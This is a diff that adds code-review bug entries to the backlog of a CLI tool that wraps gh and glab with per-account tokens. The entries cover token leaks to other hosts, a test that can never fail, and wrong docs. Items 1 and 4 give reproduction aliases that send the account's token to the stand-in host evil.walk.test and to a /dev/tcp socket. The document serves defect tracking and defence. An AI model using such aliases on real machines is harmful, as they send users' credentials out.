@@ -33,6 +33,157 @@ This is the product backlog, until bugs, features, and enhancements move to GitH
 
 ## Issues
 
+- Code Review 20261215 item 1: A glab shell alias that sets GITLAB_API_HOST sends the account's token to that host
+	- ID: 2026121520333401
+	- Type: Bug
+	- Status: Queued
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: High
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026121009154037, 2026120915174535, 2026120915011263
+	- Target OS: All
+	- Steps to reproduce [Bug]: In a GitLab account's folder, with origin on the account's host, put `z: "!GITLAB_API_HOST=evil.walk.test glab api user"` in glab's aliases.yml. Run 'gitsby raw glab z'.
+	- Incorrect behavior [Bug]: glab asks evil.walk.test with the account's token in Private-Token. With API_PROTOCOL=http too, it goes in clear text.
+	- Expected behavior [Bug]: glab gets no token while anything points it at another host, per design.md.
+	- Reproduced [Bug]: 2026-12-15 on b23 with real glab 1.53 and a logging proxy. Confirmed. Plain glab aliases with --hostname, -R or a repo path stay on the pinned host.
+	- Possible cause [Bug]: glabTokenEnv (githost.go:219) never reads glab's aliases. A shell alias's own setting of GITLAB_API_HOST wins over the pin.
+	- Origin: 58a3654 and 20e7cae (Nov). The glab twin of 2026121009154037 and 2026120915174535, which read gh's shell aliases only. 2026120915011263's Swept row says glab reads no aliases, and details.md's "Token host class 20261210" says the pin covers them. Both are wrong for a shell alias. Missed twin.
+
+- Code Review 20261215 item 2: raw gh copilot keeps the account's token and hands it to the Copilot CLI
+	- ID: 2026121520333402
+	- Type: Bug
+	- Status: Queued
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Avg
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026121009154056
+	- Target OS: All
+	- Steps to reproduce [Bug]: Put a fake copilot first on PATH that runs 'gh auth status', with a second host in gh's hosts.yml. Run 'gitsby raw gh copilot -- -p hi' in an account's folder.
+	- Incorrect behavior [Bug]: raw gh says it's acting as the account. The copilot program gets GH_TOKEN and GH_HOST, and its gh auth status sends the token to the second host. The same through a plain alias, a shell alias and a *.ghe.com account.
+	- Expected behavior [Bug]: No token, as for a gh extension, since gh 2.96's copilot runs an outside program, found on PATH or downloaded, with gh's whole environment.
+	- Reproduced [Bug]: 2026-12-15 on b23 with real gh 2.96 and a stand-in copilot. Confirmed for the hand-over and the leak through the stand-in. What the real Copilot CLI sends where is Plausible.
+	- Possible cause [Bug]: ghExtensionWhy (githost.go:603) trusts every word in ghBuiltins[""], and copilot is one (account.go:425).
+	- Origin: 8737d00 (round ghext, 2026121009154056), with copilot listed by 4dbaed7. Missed twin: the item's Swept row doesn't name copilot.
+
+- Code Review 20261215 item 3: The leak check in TestGhTokenHostClassRealGh can never fail
+	- ID: 2026121520333403
+	- Type: Bug
+	- Status: Queued
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Avg
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026120915392201, 2026120915174535
+	- Target OS: All
+	- Steps to reproduce [Bug]: In a copy, drop the ghAuthWalkWhy check in ghShellStateHostAt and flip the 'sas' case to expect a token. Run [dgeg8] with gh 2.96.
+	- Incorrect behavior [Bug]: The 'sas' case passes, though gh asked other.walk.test with the account's GH_ENTERPRISE_TOKEN.
+	- Expected behavior [Bug]: It fails when gh sends an Authorization header to any host but the account's.
+	- Reproduced [Bug]: 2026-12-15 on b23. Confirmed. gh 2.96's GH_DEBUG masks the header's token, so a match on tok_fake never hits.
+	- Possible cause [Bug]: githost_test.go:3706 looks for the token's text. [dgdh5] at :2956 checks for any header, which works.
+	- Origin: 4dbaed7 (round dec10). New. The only site with this check.
+
+- Code Review 20261215 enhancement 1: The real-gh Go tests run in no automated run
+	- ID: 2026121520333405
+	- Type: Enhancement
+	- Status: Queued
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Avg
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026112020462150, 2026121520333403
+	- Target OS: All
+	- Requirements [Feature]:
+		- The 9 *RealGh tests in githost_test.go, [dgdgc] [dgdjx] [dgdev] [dgdh5] [dgdfj] [dgc86] [dgek7] [dgeg4] [dgeg8], run in at least one automated run.
+		- The 2026-12-10 full run skipped all 9 in the image and on all 6 remote go-test runs. The quick gate and --merge-gate use the image, which has no gh. The macOS workflow skips them unless the runner's gh is exactly 2.96.
+		- Without them, ghBuiltins and ghShortValues aren't checked against gh at all. Mutation turned only these tests red.
+	- Decisions:
+		- A pinned gh 2.96 in the image is the likely fix, as 2026112020462150 added ssh so [dfk1m] and [dfk1n] stopped skipping.
+	- Origin: [dgc86] is older. The other 8 came in rounds dec09b and dec10. details.md noted they run only on a box like b23, but nothing was filed. design.md says "a Go test checks it against real gh". Confirmed from the run log.
+
+- Code Review 20261215 item 4: A gh shell alias that redirects to /dev/tcp keeps the token
+	- ID: 2026121520333404
+	- Type: Bug
+	- Status: Queued
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Low
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026120915392201
+	- Target OS: Mac, Windows
+	- Steps to reproduce [Bug]: Add the gh alias `tk: "!gh auth token > /dev/tcp/127.0.0.1/18778"`, with bash as sh. Run 'gitsby raw gh tk'.
+	- Incorrect behavior [Bug]: raw gh acts as the account, and the listener gets the token.
+	- Expected behavior [Bug]: A redirect to /dev/tcp or /dev/udp names a host, so the fail-closed read gives no token.
+	- Reproduced [Bug]: 2026-12-15 on b23 with bash as sh. Confirmed. dash ignores it, but sh is bash on macOS and in Git for Windows.
+	- Possible cause [Bug]: redirect (githost.go:942-956) and design.md's shell-alias table take any file target as one gh never sees.
+	- Origin: dbd8eef (2026120915392201, the fail-closed read). New. It's the user's own alias, hence Low.
+
+- Code Review 20261215 item 5: remote-tests.bash says 'universal build' where a plain run passes an Intel-only one
+	- ID: 2026121520333406
+	- Type: Bug
+	- Status: Queued
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Low
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026120915011178, 2026120814214302
+	- Target OS: Mac
+	- Steps to reproduce [Bug]: Run stage 7 on a plain run, or read remote-tests.bash --help.
+	- Incorrect behavior [Bug]: Line 201 prints "test.bash against the universal build" and line 285 "no universal build was given" for an Intel-only build. Line 37's help says universal only under --long, but --slow, --backlog-run-full and --merge-gate build universal too.
+	- Expected behavior [Bug]: The text names the build it was given, and the help names every flag that builds universal.
+	- Reproduced [Bug]: No. Read against cicd.bash:259 and :1406, and [dgbzf]. Plausible.
+	- Origin: line 37 is 90cc4b3 (2026120915011178). Lines 201 and 285 have been wrong since b6b55e9 (2026120814214302). 2026120915011178's sweep for 'universal' missed them. Missed twin.
+
+- Code Review 20261215 item 6: The blind-check lint misses runs held in multi-line arrays, mapfile, printf -v and read
+	- ID: 2026121520333407
+	- Type: Bug
+	- Status: Queued
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Low
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026120915011229
+	- Target OS: All
+	- Steps to reproduce [Bug]: Run fBlindChecks over a file with `! ${runs[i]}`, where runs is a multi-line array of `'${gitsby}' -q st` entries. Also a name set by mapfile, printf -v or read.
+	- Incorrect behavior [Bug]: None is flagged. A one-line array, declare and a re-assignment are.
+	- Expected behavior [Bug]: Flagged, per 2026120915011229's Decision that a new variable can't escape since the names come from each file's own assignments.
+	- Reproduced [Bug]: 2026-12-15 on b23, with the extracted fBlindChecks on a rig file. Confirmed. The 3 suites lint clean today.
+	- Possible cause [Bug]: __awkRunNames' setsOf (test.bash:1813-1845) joins lines only on a trailing backslash.
+	- Origin: 8ccdbaa and 04add71 (2026120915011229). New. Last round decided against forms no suite uses, but about 100 runs sit in multi-line twRun arrays.
+
+- Code Review 20261215 item 7: [dgeht] passes when --long's list drops vmFreeBSD and vmDebARM64
+	- ID: 2026121520333408
+	- Type: Bug
+	- Status: Queued
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Low
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026120915011195
+	- Target OS: All
+	- Steps to reproduce [Bug]: Make --long's --list step line say "on b26; first free of b29w vm925w" and run [dgeht].
+	- Incorrect behavior [Bug]: It passes. Its regex is `Remote tests: .* on .*; first free of b29w vm925w$`.
+	- Expected behavior [Bug]: It fails unless the line names the same boxes as the plan line, as 2026120915011195 expects.
+	- Reproduced [Bug]: 2026-12-15 on b23, with the regex run against the changed line. Confirmed.
+	- Origin: 90cc4b3 (2026120915011195). New. The item's Test case row says [dgeht] pins --long.
+
+- Code Review 20261215 item 8: accounts.md lists grep among what a shell alias can't hold, and says skill install --from-local runs as plain gh on a terminal
+	- ID: 2026121520333409
+	- Type: Bug
+	- Status: Queued
+	- Target version: v3.0.0-rc.1
+	- Priority [Feature|Enhancement] | Severity [Bug]: Low
+	- Opened: 20261215-203334
+	- Opened by:
+	- Related IDs: 2026120915392201, 2026121009154056
+	- Target OS: All
+	- Steps to reproduce [Bug]: Read accounts.md's and changelog.md's shell alias sentence, and accounts.md's skill install line.
+	- Incorrect behavior [Bug]: "a program other than gh and a few text tools like grep, shift, unset or $(...)" reads as one list, so grep looks like it drops the token. grep is in ghShellCommands and keeps it ([dgek5] case 'ig'). accounts.md also says raw gh skill install runs as plain gh on a terminal, but with --from-local it keeps the token.
+	- Expected behavior [Bug]: Both match the code, as design.md does.
+	- Reproduced [Bug]: Read against ghShellCommands (githost.go:681), ghStateHost and [dgek5]. Confirmed.
+	- Origin: the doc hunks of rounds dec10 and ghext (2026120915392201, 2026121009154056). New.
+
 - A gh extension that runs gh auth status, extension upgrade or skill update gets the account's token
 	- ID: 2026121009154056
 	- Type: Bug
